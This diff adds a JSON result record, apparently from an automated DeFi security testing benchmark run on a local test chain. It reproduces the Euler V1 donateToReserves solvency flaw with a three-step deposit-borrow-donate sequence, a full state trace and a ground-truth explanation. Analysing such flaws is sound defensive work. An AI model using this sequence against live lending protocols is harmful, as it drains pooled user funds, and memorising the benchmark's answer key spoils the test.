@@ -1,0 +1,191 @@
+{
+  "case": "euler-v1-donate",
+  "suite": "blind",
+  "description": "Euler V1 donateToReserves solvency bypass",
+  "executed": true,
+  "detected": true,
+  "sequences_tried": 57,
+  "steps_executed": 158,
+  "elapsed_seconds": 4.8835,
+  "minimal_sequence": [
+    {
+      "index": 0,
+      "actor": "user",
+      "action": "deposit",
+      "params": {
+        "amount": 100000000000000000000
+      },
+      "target_contract": "euler-v1-donate",
+      "expected_effect": ""
+    },
+    {
+      "index": 1,
+      "actor": "user",
+      "action": "borrow",
+      "params": {
+        "amount": 100000000000000000
+      },
+      "target_contract": "euler-v1-donate",
+      "expected_effect": ""
+    },
+    {
+      "index": 2,
+      "actor": "user",
+      "action": "donate",
+      "params": {
+        "amount": 100000000000000000000
+      },
+      "target_contract": "euler-v1-donate",
+      "expected_effect": ""
+    }
+  ],
+  "minimal_len": 3,
+  "observed": {
+    "collateral_value": 0,
+    "liability_value": 357142857145014471
+  },
+  "verdict": "INDEPENDENTLY_VERIFIED",
+  "independently_verified": true,
+  "control_reproduced": false,
+  "invariant_ids": [
+    "INV-SOLVENCY"
+  ],
+  "trace": [
+    {
+      "index": 0,
+      "actor": "user",
+      "operation": "deposit",
+      "params": {
+        "amount": 100000000000000000000
+      },
+      "provenance": "executed",
+      "transport": "evm",
+      "status": "ok",
+      "accepted": true,
+      "http_status": null,
+      "error": "",
+      "latency_ms": 21.621,
+      "before": {
+        "collateral_value": 0,
+        "liability_value": 0
+      },
+      "after": {
+        "collateral_value": 0,
+        "liability_value": 0
+      },
+      "violated": [],
+      "response": {
+        "tx": "0xbdd42e67c137350edac2d64b47db0cca6e781413a45b90a6a1ff07e6dda94103",
+        "gasUsed": "0x20d29"
+      }
+    },
+    {
+      "index": 1,
+      "actor": "user",
+      "operation": "borrow",
+      "params": {
+        "amount": 100000000000000000
+      },
+      "provenance": "executed",
+      "transport": "evm",
+      "status": "ok",
+      "accepted": true,
+      "http_status": null,
+      "error": "",
+      "latency_ms": 21.804,
+      "before": {
+        "collateral_value": 0,
+        "liability_value": 0
+      },
+      "after": {
+        "collateral_value": 75021052631578197368,
+        "liability_value": 100000000000000000
+      },
+      "violated": [],
+      "response": {
+        "tx": "0xa8fea77744cd7dd6602439f7aa0d60567b235bb0aae646ee83510ea4ab0fdba3",
+        "gasUsed": "0x2784b"
+      }
+    },
+    {
+      "index": 2,
+      "actor": "user",
+      "operation": "donate",
+      "params": {
+        "amount": 100000000000000000000
+      },
+      "provenance": "executed",
+      "transport": "evm",
+      "status": "ok",
+      "accepted": true,
+      "http_status": null,
+      "error": "",
+      "latency_ms": 21.666,
+      "before": {
+        "collateral_value": 75021052631578197368,
+        "liability_value": 100000000000000000
+      },
+      "after": {
+        "collateral_value": 0,
+        "liability_value": 357142857145014471
+      },
+      "violated": [
+        "INV-SOLVENCY"
+      ],
+      "response": {
+        "tx": "0xef91d0550e49e96fe696f74b7c3679847d98b53ffb2c8df950ba386f8101a362",
+        "gasUsed": "0x1402d"
+      }
+    }
+  ],
+  "adapter": {
+    "name": "euler-v1-donate",
+    "transport": "evm",
+    "scope": {
+      "asset": "euler-v1-donate",
+      "authorized": true,
+      "reference": "local-evm:blackheart/statespace/runtime/evm (vendored DVDF v4.1.0 / OpenZeppelin Ethernaut)",
+      "allowed_hosts": [
+        "127.0.0.1",
+        "::1"
+      ],
+      "allowed_ports": [],
+      "allow_process_exec": false,
+      "notes": "ephemeral local anvil node; external bytecode; no network, no real funds",
+      "extra_evidence": []
+    },
+    "budget": {
+      "max_operations": 200000,
+      "max_seconds": 300.0,
+      "max_operations_per_run": 64,
+      "operations_used": 296,
+      "seconds_used": 5.168
+    },
+    "timeout": 30.0,
+    "loaded": true,
+    "meta": {
+      "node": "http://127.0.0.1:42479",
+      "contracts": {
+        "token": "0x8464135c8f25da09e49bc8782676a84730c318bc",
+        "impl_installer": "0x71c95911e9a5d330f4d621842ec243ee1343292e",
+        "impl_markets": "0x948b3c65b89df0b4894abe91e6d02fe579834f8f",
+        "impl_liquidation": "0x712516e61c8b383df4a63cfe83d7701bce54b03e",
+        "impl_governance": "0xbcf26943c0197d2ee0e5d05c716be60cc2761508",
+        "impl_exec": "0x59f2f1fcfe2474fd5f0b9ba1e73ca90b143eb8d0",
+        "impl_etoken": "0xc6ba8c3233ecf65b761049ef63466945c362edd2",
+        "impl_dtoken": "0x1275d096b9dbf2347bd2a131fb6bdab0b4882487",
+        "impl_irmDefault": "0x05aa229aec102f78ce0e852a812a388f076aa555",
+        "bootstrap": "0x0b48af34f4c854f5ae1a3d587da471fea45bad52",
+        "euler": "0x6f62d12568c81dc0fb38426b7cdba2d265f89b29",
+        "etoken": "0x461670a3ca0b95d7341796fbcc3eeab74ecb270c",
+        "dtoken": "0x50e550a97d7ac3630a9dd73f9d4da3c3e43214c5"
+      },
+      "snapshot_id": "0x0"
+    }
+  },
+  "errors": [],
+  "ground_truth": "`donateToReserves` reduces the caller's eToken balance (collateral) without calling `checkLiquidity`, unlike withdraw/transfer/burn. A borrower can donate the whole deposit to the reserves and remain underwater; the debt is not repaid and the account becomes liquidatable, so the loss is socialised to the pool.",
+  "target": "Euler V1",
+  "repository": "https://github.com/euler-legacy-xyz/euler-contracts",
+  "commit": "24da0f2de98d984b0007133b2c251e7fbbda4115"
+}
